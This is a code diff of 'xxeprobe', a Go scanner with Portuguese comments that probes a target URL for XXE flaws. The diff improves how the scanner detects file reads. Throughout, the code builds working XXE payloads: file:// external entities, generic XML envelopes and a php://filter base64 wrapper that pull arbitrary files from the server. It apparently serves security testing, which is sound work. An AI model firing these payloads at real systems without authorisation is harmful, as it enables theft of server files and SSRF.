@@ -5,8 +5,10 @@
 package main
 
 import (
+	"bytes"
 	"context"
 	"crypto/tls"
+	"encoding/base64"
 	"flag"
 	"fmt"
 	"io"
@@ -22,6 +24,14 @@ const (
 	toolName     = "xxeprobe"
 	agentePadrao = "xxeprobe"
 )
+
+// houveResposta: ao menos uma requisição obteve resposta (distingue "testado e
+// limpo" de "alvo inalcançável" no evento end).
+var houveResposta bool
+
+// reBase64 captura blobs base64 na resposta (payload php-filter devolve o arquivo
+// codificado — sem decodificar, a assinatura nunca casaria = falso-negativo).
+var reBase64 = regexp.MustCompile(`[A-Za-z0-9+/]{24,}={0,2}`)
 
 type listaFlag []string
 
@@ -112,6 +122,10 @@ func main() {
 		uso()
 		os.Exit(2)
 	}
+	if strings.TrimSpace(o.data) != "" && !strings.Contains(o.data, "&XXE;") {
+		msg("-data fornecido sem o marcador &XXE;; ele será ignorado e serão usados envelopes genéricos. Coloque &XXE; onde a entidade deve ser inserida.")
+	}
+
 	inicio := time.Now()
 	emit("begin", evt{"v": 1, "argv": os.Args[1:], "start": inicio.UTC().Format(time.RFC3339), "target": o.url})
 
@@ -136,7 +150,11 @@ func main() {
 		enviarOOB(cli, &o)
 	}
 
-	emit("end", evt{"ok": true, "count": jsonCount(), "dur_ms": time.Since(inicio).Milliseconds()})
+	fim := evt{"ok": houveResposta, "count": jsonCount(), "dur_ms": time.Since(inicio).Milliseconds()}
+	if !houveResposta {
+		fim["err"] = "nenhuma resposta do alvo (inalcançável?)"
+	}
+	emit("end", fim)
 	flushJSON()
 	if !achou {
 		os.Exit(1)
@@ -153,9 +171,13 @@ func alvosPadrao() []alvoArquivo {
 // filtroLinha dá um trecho esperado para um arquivo customizado (sem assinatura
 // conhecida, usa o próprio nome como fraca âncora — o operador confirma).
 func filtroLinha(arq string) string {
-	base := arq
-	if i := strings.LastIndexAny(arq, `/\`); i >= 0 {
-		base = arq[i+1:]
+	t := strings.TrimRight(arq, `/\`)
+	base := t
+	if i := strings.LastIndexAny(t, `/\`); i >= 0 {
+		base = t[i+1:]
+	}
+	if base == "" { // caminho só com separadores: usa o nome cru (nunca regex vazia)
+		base = arq
 	}
 	return base
 }
@@ -167,27 +189,64 @@ func provaInBand(cli *http.Client, o *opcoes, af alvoArquivo) bool {
 			msg("erro: " + err.Error())
 			continue
 		}
-		emit("http", evt{"url": o.url, "status": status, "method": strings.ToUpper(o.metodo)})
-		if af.re.Match(body) {
-			trecho := primeiraLinhaCasada(af.re, body)
-			emit("finding", evt{
-				"ftype": "xxe-file-read", "sev": "crit", "title": "XXE — leitura de arquivo (in-band)",
-				"url":    o.url,
-				"detail": fmt.Sprintf("payload %s leu %s: a resposta trouxe a assinatura do arquivo (%q). XXE confirmado — leitura arbitrária de arquivos, SSRF e possivelmente RCE (expect://).", p.rotulo, af.rotulo, trecho),
-				"valor":  af.caminho,
-			})
-			if !jsonOut {
-				fmt.Printf("[CRIT] XXE file-read %s via %s — %q\n", af.rotulo, p.rotulo, trecho)
+		emit("http", evt{"url": o.url, "status": status, "method": strings.ToUpper(o.metodo), "bytes": len(body)})
+
+		// Remove a reflexão do próprio payload antes de casar: o caminho aparece no
+		// file:// do DOCTYPE, então um endpoint que apenas ecoa o XML casaria com a
+		// âncora (basename do arquivo) sem ter lido nada — falso-positivo. Sobra o
+		// que o parser realmente expandiu (conteúdo do arquivo).
+		limpo := body
+		for _, frag := range []string{p.xml, url.QueryEscape(p.xml)} {
+			if frag != "" {
+				limpo = bytes.ReplaceAll(limpo, []byte(frag), nil)
 			}
+		}
+
+		if af.re.Match(limpo) {
+			relatar(o, af, p.rotulo, primeiraLinhaCasada(af.re, limpo))
 			return true
+		}
+		// php-filter: o arquivo volta em base64 — decodifica os blobs e tenta casar
+		if p.b64 {
+			for _, blob := range reBase64.FindAll(limpo, -1) {
+				if dec := decodeBase64(blob); dec != nil && af.re.Match(dec) {
+					relatar(o, af, p.rotulo+" (base64 decodificado)", primeiraLinhaCasada(af.re, dec))
+					return true
+				}
+			}
 		}
 	}
 	return false
 }
 
+func relatar(o *opcoes, af alvoArquivo, rotulo, trecho string) {
+	emit("finding", evt{
+		"ftype": "xxe-file-read", "sev": "crit", "title": "XXE — leitura de arquivo (in-band)",
+		"url":    o.url,
+		"detail": fmt.Sprintf("payload %s leu %s: a resposta trouxe a assinatura do arquivo (%q). XXE confirmado — leitura arbitrária de arquivos, SSRF e possivelmente RCE (expect://).", rotulo, af.rotulo, trecho),
+		"valor":  af.caminho,
+	})
+	if !jsonOut {
+		fmt.Printf("[CRIT] XXE file-read %s via %s — %q\n", af.rotulo, rotulo, trecho)
+	}
+}
+
+// decodeBase64 tenta std e raw (com/sem padding); nil se não decodifica.
+func decodeBase64(blob []byte) []byte {
+	s := string(blob)
+	if d, err := base64.StdEncoding.DecodeString(s); err == nil {
+		return d
+	}
+	if d, err := base64.RawStdEncoding.DecodeString(strings.TrimRight(s, "=")); err == nil {
+		return d
+	}
+	return nil
+}
+
 type payload struct {
 	rotulo string
 	xml    string
+	b64    bool // resposta esperada em base64 (php-filter): decodificar antes de casar
 }
 
 func payloadsInBand(template, caminho string) []payload {
@@ -198,22 +257,22 @@ func payloadsInBand(template, caminho string) []payload {
 	doctype := fmt.Sprintf(`<!DOCTYPE r [<!ENTITY xxe SYSTEM "%s">]>`, uri)
 	var out []payload
 	if strings.Contains(template, "&XXE;") {
-		// injeta no template do usuário: prepende DOCTYPE e troca o marcador
-		corpo := strings.Replace(template, "&XXE;", "&xxe;", 1)
+		// injeta no template do usuário: prepende DOCTYPE e troca todos os marcadores
+		corpo := strings.ReplaceAll(template, "&XXE;", "&xxe;")
 		corpo = garanteDoctype(corpo, doctype)
-		out = append(out, payload{"template-usuário", corpo})
+		out = append(out, payload{"template-usuário", corpo, false})
 		return out
 	}
 	// envelopes genéricos (endpoints que ecoam o XML parseado)
 	for _, raiz := range []string{"r", "root", "data", "x", "foo", "root xmlns=\"\""} {
 		tag := strings.Fields(raiz)[0]
 		dt := strings.Replace(doctype, "r [", tag+" [", 1)
-		out = append(out, payload{"envelope <" + tag + ">", fmt.Sprintf(`<?xml version="1.0"?>%s<%s>&xxe;</%s>`, dt, tag, tag)})
+		out = append(out, payload{"envelope <" + tag + ">", fmt.Sprintf(`<?xml version="1.0"?>%s<%s>&xxe;</%s>`, dt, tag, tag), false})
 	}
 	// php filter wrapper (base64, para arquivos que quebram o parser XML)
 	phpuri := "php://filter/convert.base64-encode/resource=" + caminho
 	dtp := fmt.Sprintf(`<!DOCTYPE r [<!ENTITY xxe SYSTEM "%s">]>`, phpuri)
-	out = append(out, payload{"php-filter-base64", fmt.Sprintf(`<?xml version="1.0"?>%s<r>&xxe;</r>`, dtp)})
+	out = append(out, payload{"php-filter-base64", fmt.Sprintf(`<?xml version="1.0"?>%s<r>&xxe;</r>`, dtp), true})
 	return out
 }
 
@@ -277,6 +336,7 @@ func enviar(cli *http.Client, o *opcoes, corpo string) (int, []byte, error) {
 		return 0, nil, err
 	}
 	defer resp.Body.Close()
+	houveResposta = true
 	b, _ := io.ReadAll(io.LimitReader(resp.Body, 2<<20))
 	return resp.StatusCode, b, nil
 }
